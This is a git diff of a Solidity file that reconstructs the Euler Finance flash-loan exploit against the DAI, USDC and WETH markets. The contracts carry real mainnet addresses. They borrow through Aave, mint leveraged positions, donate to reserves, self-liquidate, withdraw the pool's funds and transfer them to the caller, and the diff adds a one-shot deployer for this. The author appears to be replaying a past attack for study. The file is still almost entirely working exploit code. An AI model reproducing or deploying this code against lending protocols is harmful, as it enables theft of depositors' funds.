@@ -1,8 +1,8 @@
 // SPDX-License-Identifier: MIT
 pragma solidity ^0.8.13;
 
-// import "@openzeppelin/contracts/interfaces/IERC20.sol";
-import "@openzeppelin/contracts/token/ERC20/utils/SafeERC20.sol";
+import "forge-std/interfaces/IERC20.sol";
+// import "@openzeppelin/contracts/token/ERC20/utils/SafeERC20.sol";
 // import "@uniswap-v2-core/contracts/interfaces/IUniswapV2Pair.sol";
 // import "@uniswap-v3-periphery/contracts/interfaces/ISwapRouter.sol";
 import { Test, console } from "forge-std/Test.sol";
@@ -27,12 +27,14 @@ interface IeToken is IERC20{
     function mint(uint256 subAccountId, uint256 amount) external;
     function donateToReserves(uint256 subAccountId, uint256 amount) external;
     function convertBalanceToUnderlying(uint256 shares) external view returns (uint256);
+    // function decimals() external returns (uint256);
 }
 interface IdToken is IERC20{
     function borrow(uint256 subAccountId, uint256 amount) external;
     function mint(uint256 subAccountId, uint256 amount) external;
     function balanceOfUnderlying(address account) external view returns (uint256);
     function repay(uint256 subAccountId, uint256 amount) external;
+    // function decimals() external returns (uint256);
 }
 
 interface IWETH is IERC20 {
@@ -60,12 +62,22 @@ enum Target {
 * This/these contracts are the complete attack with the generic logic for all the Euluer exploit attacks (DAI, USDC, WETH)
 * Refer to "EulerAttack.sol" for my initial run through of the logic for just the DAI attack
 * DAI Tx hash: https://etherscan.io/tx/0xc310a0affe2169d1f6feec1c63dbc7f7c62a887fa48795d327d4d2da2d6b111d
-* WETH tx hash: https://etherscan.io/tx/0x465a6780145f1efe3ab52f94c006065575712d2003d83d85481f3d110ed131d9
-* USDC tx hash: https://etherscan.io/tx/0x1e2b3c4d5e6f7a8b9c0d1e2f3a4b5c6d7e8f9a0b1c2d3e4f5a6b7c8d9e0f1g2h
+* USDC tx hash: https://etherscan.io/tx/0x465a6780145f1efe3ab52f94c006065575712d2003d83d85481f3d110ed131d9
+* WETH tx hash: https://etherscan.io/tx/0x47ac3527d02e6b9631c77fad1cdee7bfa77a8a7bfd4880dccbda5146ace4088f
 */
+
+contract EulerExploitDeployer {
+    constructor(Target _target) {
+        // Deploy the EulerExploiterComplete contract with the target address
+        EulerExploiterComplete mainExploiter = new EulerExploiterComplete();
+        mainExploiter.attack(_target, msg.sender);
+    }
+}
+
+
 contract EulerExploiterComplete {
 
-    using SafeERC20 for IERC20;
+    // using SafeERC20 for IERC20;
 
     address EULER_POOL = 0x27182842E098f60e3D576794A5bFFb0777E025d3; //I thnk pool is the best name??? I don't think we interact with it directly but need to approve it for deposits
     // IEulerMarkets public constant EULER_MARKETS = IEulerMarkets(0x3520d5A913427E6f0D6A83e07CcB7c3415A9Ed5e);
@@ -85,12 +97,10 @@ contract EulerExploiterComplete {
     address constant eWETH_ADDR = 0x1b808F49ADD4b8C6b5117d9681cF7312Fcf0dC1D;
     address constant dWETH_ADDR = 0x62e28f054efc24b26A794F5C1249B6349454352C;
 
-    constructor() {
-        
-    }
+    constructor() {}
 
-    function attack(Target _target) external {
-        console.log("INSIDE ATTACK FUNCTION");
+    function attack(Target _target, address _proposer) external {
+        // console.log("INSIDE ATTACK FUNCTION");
         // console.log("msg sender: ", msg.sender);
         // console.log("this address", address(this));
 
@@ -147,7 +157,9 @@ contract EulerExploiterComplete {
         string[3] memory tokenNames = ["DAI", "USDC", "WETH"];
         // console.log("Target: ", tokenNames[uint256(_target)]);
         console.log("Flashloan completed for asset: ", tokenNames[uint256(_target)]);
-
+        console.log("Final Balance: ", IERC20(assets[0]).balanceOf(address(this)));
+        bool success = IERC20(assets[0]).transfer(_proposer, IERC20(assets[0]).balanceOf(address(this)));
+        require(success, "Transfer to msg.sender failed");
     }
 
     function executeOperation(
@@ -157,15 +169,16 @@ contract EulerExploiterComplete {
         address initiator,
         bytes calldata params
   ) external returns (bool) {
-        console.log("INSIDE EXECUTE OPERATION");
+        // console.log("INSIDE EXECUTE OPERATION");
         // console.log("address(this): ", address(this));
         // console.log("DAI BALANCE: ", DAI.balanceOf(address(this)));
 
         (address tokenAddr, address eTokenAddr, address dTokenAddr) = abi.decode(params, (address, address, address));
 
-        secondExploitContract secondContract = new secondExploitContract();
+        EulerAttacker secondContract = new EulerAttacker();
         // console.log("Second contract address: ", address(secondContract));
 
+        
         (bool success, ) = address(secondContract).delegatecall(
             abi.encodeWithSignature(
                 "enterMarket(address,address,address)",
@@ -179,9 +192,9 @@ contract EulerExploiterComplete {
 
         for (uint256 i = 0; i < assets.length; i++) {
             uint256 amountOwed = amounts[i] + premiums[i];
-            console.log("Amount owed for asset %s: %s", assets[i], amountOwed);
-            console.log("Balance before repayment: %s", IERC20(assets[i]).balanceOf(address(this)));
-            console.log(amountOwed <= IERC20(assets[i]).balanceOf(address(this)));
+            // console.log("Amount owed for asset %s: %s", assets[i], amountOwed);
+            // console.log("Balance before repayment: %s", IERC20(assets[i]).balanceOf(address(this)));
+            // console.log(amountOwed <= IERC20(assets[i]).balanceOf(address(this)));
             IERC20(assets[i]).approve(address(AAVE_LENDING_POOL), amountOwed);
         }
         initiator;params;
@@ -189,9 +202,9 @@ contract EulerExploiterComplete {
     }
 }
 
-contract secondExploitContract {
+contract EulerAttacker {
 
-    using SafeERC20 for IERC20;
+    // using SafeERC20 for IERC20;
 
     address EULER_POOL = 0x27182842E098f60e3D576794A5bFFb0777E025d3; //I thnk pool is the best name??? I don't think we interact with it directly but need to approve it for deposits
     // IEulerMarkets public constant EULER_MARKETS = IEulerMarkets(0x3520d5A913427E6f0D6A83e07CcB7c3415A9Ed5e);
@@ -213,47 +226,64 @@ contract secondExploitContract {
     // }
 
     function enterMarket(address _token, address _eToken, address _dToken) public {
-        console.log("INSIDE SECOND CONTRACT ENTER MARKET");
+        // console.log("INSIDE SECOND CONTRACT ENTER MARKET");
         Token = IERC20(_token);
         eToken = IeToken(_eToken);
         dToken = IdToken(_dToken);
 
-        uint256 depositAmount = eToken.balanceOf(address(this)) * 2 / 3;
+        uint256 depositAmount = Token.balanceOf(address(this)) * 2 / 3; 
 
-        Token.forceApprove(address(EULER_POOL), depositAmount);
+        Token.approve(address(EULER_POOL), depositAmount);
         eToken.deposit(0, depositAmount);
+        // console.log("Firsat deposit: ", depositAmount);
+        // console.log("etoken Balance after deposit: ", eToken.balanceOf(address(this)));
+        // console.log("dtoken Balance after deposit: ", dToken.balanceOf(address(this)));
+        
 
-        uint256 mintAmount = eToken.balanceOf(address(this)) * 10;
+        uint256 mintAmount = 10* (eToken.balanceOf(address(this))/(10**eToken.decimals())) * (10**Token.decimals());
+        // console.log("mintAmount: ", mintAmount);
+        IEulerMarkets(0x3520d5a913427E6F0D6A83E07ccD4A4da316e4d3).enterMarket(0, _token);
+        // console.log("Entered market for: ", _token);
+        // address[] memory test = IEulerMarkets(0x3520d5a913427E6F0D6A83E07ccD4A4da316e4d3).getEnteredMarkets(address(this)); // Enter the market for DAI - nvm this was not needed
+        // console.log("Entered Markets: ", test.length);
+        // console.log("e decimals:", eToken.decimals());
+        // console.log("std decimals:" , Token.decimals()); //of course.. I see why DAI was working but USDC wasn't 1e6 != 1e18 who knew
         eToken.mint(0, mintAmount);
+        // eToken.borrow(0, mintAmount);
+        // console.log('Token Balance after first mint: ', Token.balanceOf(address(this)));
+        // console.log("eToken Balance after first mint: ", eToken.balanceOf(address(this)));
+        // console.log("dToken Balance After First mint: ", dToken.balanceOf(address(this)));
 
-        depositAmount = eToken.balanceOf(address(this));
+        // console.log("mintAmount in underlying: ", (mintAmount * eToken.convertBalanceToUnderlying(1e18)) / 1e18); // Ok I actually had this wrong in the first contract - I guess it still worked for the DAI quantities
 
-        Token.forceApprove(address(EULER_POOL), depositAmount); //
+        depositAmount = Token.balanceOf(address(this));
+
+        Token.approve(address(EULER_POOL), depositAmount);
+        // console.log("second deposit amount: ", depositAmount);
         eToken.deposit(0, depositAmount); // Deposit the rest of the borrowed DAI to make position healthier
-        console.log("deposited rest of borrowed Token to make position healthier");
-        // console.log("eDAI Gained from second deposit: ", (eDAI.balanceOf(address(this)) - eDAIBalance)/1e18);
-        // console.log("dDAI Gained from second deposit: ", dDAI.balanceOf(address(this)) - dDAIBalance);
-        // console.log("DAI Gained from second deposit: ", DAI.balanceOf(address(this)) - DAIBalance);
+        // console.log("deposited rest of borrowed Token to make position healthier");
 
         eToken.mint(0, mintAmount); // Mint more eDAI to increase the position health
 
-        console.log("Token BALANCE AFTER SECOND MINT: ", Token.balanceOf(address(this)));
-        console.log("eToken BALANCE AFTER SECOND MINT: ", eToken.balanceOf(address(this)));
-        console.log("dToken BALANCE AFTER SECOND MINT: ", dToken.balanceOf(address(this)));
+        // console.log("Token BALANCE AFTER SECOND MINT: ", Token.balanceOf(address(this)));
+        // console.log("eToken BALANCE AFTER SECOND MINT: ", eToken.balanceOf(address(this)));
+        // console.log("dToken BALANCE AFTER SECOND MINT: ", dToken.balanceOf(address(this)));
 
         // uint256 status = IEulerPool(EULER_POOL).getAccountStatus(address(this));
         // console.log("Euler Account Status: ", status);
 
-        eToken.donateToReserves(0, 100_000_000e18); // Donate 100,000,000 eToken to reserves to make position healthy
+        uint256 donateAmount = 10 * depositAmount * (10**eToken.decimals()) / (10**Token.decimals());
 
-        console.log("Token BALANCE AFTER DONATE TO RESERVES: ", Token.balanceOf(address(this)));
-        console.log("eToken BALANCE AFTER DONATE TO RESERVES: ", eToken.balanceOf(address(this)));
-        console.log("dToken BALANCE AFTER DONATE TO RESERVES: ", dToken.balanceOf(address(this)));
+        eToken.donateToReserves(0, donateAmount); // Donate 100,000,000 eToken to reserves to make position healthy
+
+        // console.log("Token BALANCE AFTER DONATE TO RESERVES: ", Token.balanceOf(address(this)));
+        // console.log("eToken BALANCE AFTER DONATE TO RESERVES: ", eToken.balanceOf(address(this)));
+        // console.log("dToken BALANCE AFTER DONATE TO RESERVES: ", dToken.balanceOf(address(this)));
 
         // address[] memory test = IEulerMarkets(0x3520d5a913427E6F0D6A83E07ccD4A4da316e4d3).getEnteredMarkets(address(this)); // Enter the market for DAI - nvm this was not needed
         // console.log("Entered Markets: ", test.length);
 
-        console.log("Exploit msg.sender: ", msg.sender);
+        // console.log("Exploit msg.sender: ", msg.sender);
         // console.log("Exploit address: ", address(this));
 
         new EulerExploitLiquidator(address(this), address(Token), address(eToken), address(dToken));
@@ -266,8 +296,8 @@ interface IEulerLiquidation {
         address violator,
         address underlying, // the debt asset (DAI)
         address collateral, // the collateral asset (also DAI in this leg)
-        uint repay,         // how much of violator’s DAI debt you’ll repay (in underlying units)
-        uint minYield       // min eToken “yield” you expect (slippage guard)
+        uint repay,         // how much of violator's DAI debt you'll repay (in underlying units)
+        uint minYield       // min eToken "yield" you expect (slippage guard)
     ) external;
     struct LiquidationOpportunity {
         uint repay;
@@ -303,77 +333,65 @@ contract EulerExploitLiquidator {
     IdToken public dToken;
 
     constructor(address _proposer, address _token, address _eToken, address _dToken) {
-        console.log("INSIDE LIQUIDATOR CONTRACT");
+        // console.log("INSIDE LIQUIDATOR CONTRACT");
         Token = IERC20(_token);
         eToken = IeToken(_eToken);
         dToken = IdToken(_dToken);
         
         // console.log(dDAI.balanceOfUnderlying(msg.sender));
-        uint256 shares = dToken.balanceOf(msg.sender);
-        console.log(shares);
+        // uint256 shares = dToken.balanceOf(msg.sender);
+        // console.log(shares);
         // uint256 acc = IEulerMarkets(0x3520d5a913427E6F0D6A83E07ccD4A4da316e4d3).interestAccumulator(address(DAI));
         // uint256 debt = (shares * acc) / 1e27;
         // console.log("Debt: ", debt);
 
         IEulerLiquidation.LiquidationOpportunity memory liq = EulerLiquidation.checkLiquidation(address(this), msg.sender, _token, _token);
-        console.log("Liquidation Opportunity - repay: ", liq.repay);
-        console.log("Liquidation Opportunity - yield: ", liq.yield);
-        console.log("Liquidation Opportunity - healthScore: ", liq.healthScore);
-        console.log("Liquidation Opportunity - baseDiscount: ", liq.baseDiscount);
-        console.log("Liquidation Opportunity - discount: ", liq.discount);
-        console.log("Liquidation Opportunity - conversionRate: ", liq.conversionRate);
+        // console.log("Liquidation Opportunity - repay: ", liq.repay);
+        // console.log("Liquidation Opportunity - yield: ", liq.yield);
+        // console.log("Liquidation Opportunity - healthScore: ", liq.healthScore);
+        // console.log("Liquidation Opportunity - baseDiscount: ", liq.baseDiscount);
+        // console.log("Liquidation Opportunity - discount: ", liq.discount);
+        // console.log("Liquidation Opportunity - conversionRate: ", liq.conversionRate);
 
         EulerLiquidation.liquidate(
-            msg.sender, _token, _token, liq.repay, liq.yield
+            msg.sender, _token, _token, liq.repay, liq.yield-1 // That -1 fixed ALL my problems
         );
+        // console.log("Liquidation complete");
+        // console.log("Token BALANCE: ", Token.balanceOf(address(this)));
+        // console.log("eToken BALANCE: ", eToken.balanceOf(address(this)));
+        // console.log("dToken BALANCE: ", dToken.balanceOf(address(this)));
+        // console.log("Token BALANCE OF exploiter: ", Token.balanceOf(msg.sender));
+        // console.log("eToken BALANCE OF exploiter: ", eToken.balanceOf(msg.sender));
+        // console.log("dToken BALANCE OF exploiter: ", dToken.balanceOf(msg.sender));
         
-        console.log("Liquidation complete");
-        console.log("Token BALANCE: ", Token.balanceOf(address(this)));
-        console.log("eToken BALANCE: ", eToken.balanceOf(address(this)));
-        console.log("dToken BALANCE: ", dToken.balanceOf(address(this)));
-        console.log("Token BALANCE OF exploiter: ", Token.balanceOf(msg.sender));
-        console.log("eToken BALANCE OF exploiter: ", eToken.balanceOf(msg.sender));
-        console.log("dToken BALANCE OF exploiter: ", dToken.balanceOf(msg.sender));
-        
-        //312 > 2260
-
-        // DAI.approve(address(EULER_POOL), eDAI.balanceOf(address(this))); //
-        // dDAI.repay(0, liq.repay); // Repay all dDAI
-        // console.log("Repaid all dDAI");
-        // console.log("DAI BALANCE AFTER REPAY: ", DAI.balanceOf(address(this)));
-        // console.log("eDAI BALANCE AFTER REPAY: ", eDAI.balanceOf(address(this)));
-        // console.log("dDAI BALANCE AFTER REPAY: ", dDAI.balanceOf(address(this)));
-        // eDAI.approve(address(EULER_POOL), eDAI.balanceOf(address(this))); // Approve eDAI for withdrawal
-        // dDAI.approve(address(EULER_POOL), dDAI.balanceOf(address(this))); // Approve dDAI for repayment
-        // dDAI.repay(0, dDAI.balanceOf(address(this))); // Repay all dDAI
-
-        //You know what looking at the tx I'm pretty sure they just withdrew all eDAI they could, and left the position open
         
         //collateral in underlying
         uint256 eShares = eToken.balanceOf(address(this));
         uint256 C = eToken.convertBalanceToUnderlying(eShares);
-        console.log("Collateral in underlying: ", C); // Convert to human-readable format
+        // console.log("Collateral in underlying: ", C);
+
         // debt in underlying
         uint256 dShares = dToken.balanceOf(address(this));
-        uint256 acc = EulerMarkets.interestAccumulator(address(Token)); // 1e27
-        uint256 D = (dShares * acc) / 1e27;
-        console.log("Debt in underlying: ", D); // Convert to human-readable format
-        uint256 amounttoWithdraw = C - D -1e18; // Amount to withdraw in underlying units
-        console.log("Amount to withdraw in underlying units: ", amounttoWithdraw);
-        console.log("Token balance of Pool:", Token.balanceOf(EULER_POOL)); //oh hahaha I was wondering why the HELL my amount to withdraw was reverting... THE POOL DOESN'T HAVE ENOUGH Token
+        uint256 acc = EulerMarkets.interestAccumulator(address(Token));
+        uint256 D = (dShares * acc) / 1e27; // Convert to human-readable format
+        // console.log("Debt in underlying: ", D); 
+
+        uint256 amounttoWithdraw = C - D; // Amount to withdraw in underlying units
+        // console.log("Amount to withdraw in underlying units: ", amounttoWithdraw);
+        // console.log("Token balance of Pool:", Token.balanceOf(EULER_POOL)); //oh hahaha I was wondering why the HELL my amount to withdraw was reverting... THE POOL DOESN'T HAVE ENOUGH Token
         if (amounttoWithdraw > Token.balanceOf(EULER_POOL)) {
             amounttoWithdraw = Token.balanceOf(EULER_POOL);
         }
         eToken.withdraw(0, amounttoWithdraw); // Withdraw all eToken to Token
-        console.log("Withdrew all eToken to Token");
-        console.log("Token BALANCE AFTER WITHDRAW: ", Token.balanceOf(address(this)));
-        console.log("eToken BALANCE AFTER WITHDRAW: ", eToken.balanceOf(address(this)));
-        console.log("dToken BALANCE AFTER WITHDRAW: ", dToken.balanceOf(address(this)));
+        // console.log("Withdrew all eToken to Token");
+        // console.log("Token BALANCE AFTER WITHDRAW: ", Token.balanceOf(address(this)));
+        // console.log("eToken BALANCE AFTER WITHDRAW: ", eToken.balanceOf(address(this)));
+        // console.log("dToken BALANCE AFTER WITHDRAW: ", dToken.balanceOf(address(this)));
 
         // console.log("Liquidator msg.sender: ", msg.sender);
 
         Token.transfer(_proposer, Token.balanceOf(address(this))); // Transfer all Token to the exploiter
-        console.log("Proposer:" , _proposer);
+        // console.log("Proposer:" , _proposer);
     }
 
     
